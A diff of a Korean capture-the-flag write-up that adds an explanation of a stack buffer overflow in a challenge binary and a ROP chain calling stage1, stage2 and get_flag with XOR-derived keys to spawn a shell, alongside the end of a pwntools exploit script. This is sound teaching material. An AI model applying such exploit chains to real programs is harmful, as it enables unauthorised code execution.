@@ -29,13 +29,10 @@ execute_stage2() 함수는 stage1에서 정한 stage_key와 `0xF00DBABE`와 xor�
 ![get_flag()](8cd9060f4d.png)
 get_flag() 함수에서는 stage1, stage2 완료 여부를 확인하고, check_alignment() 함수로 16바이트 정렬이 되어 있는지 체크 후에 stage_key와 `0x12345678` 함수를 입력 값과 비교하여 같으면 쉘을 실행한다.
 ![checksec](121b71488f.png)
-<empty-block/>
+Full RELRO, canary, PIE를 제외한 보호 기법들이 걸려있다.
 # Vuln
-먼저, vulnerable() 함수에서 0x10 크기의 버퍼에 0x100 크기의 값을 입력받아 bof가 
-<empty-block/>
-<empty-block/>
-<empty-block/>
-<empty-block/>
+먼저, vulnerable() 함수에서 0x10 크기의 버퍼에 0x100 크기의 값을 입력받아 bof가 발생하고, ROP로 원하는 함수들을 실행할 수 있다.
+플래그를 얻기 위해서는 stage1, stage2, get_flag 함수들을 실행해야 하는데, 정상적인 프로그램에서는 실행이 되지 않아 ROP로 각각 알맞은 입력 값을 넣어 함수를 실행시키면 쉘을 딸 수 있다.
 # Exploit
 ```python
 from pwn import *
@@ -72,6 +69,7 @@ payload += pop_rdi_ret+final_key+ret+get_flag
 p.sendlineafter(b'Input: ', payload)
 p.interactive()
 ```
+ROP로 맨 처음 stage_key와 stage1 xor 값인 `0xCAFEBABE`를 xor한 값을 rdi에 넣고 stage1 함수를 실행시키고, `0xCAFEBABE`로 바뀐 stage_key와 stage2 xor 값인 `0xF00DBABE`를 xor 한 값을 stage2 함수에 넣어서 호출한 다음
 <empty-block/>
 ![](33c974e373.png)
 플래그를 얻을 수 있다.
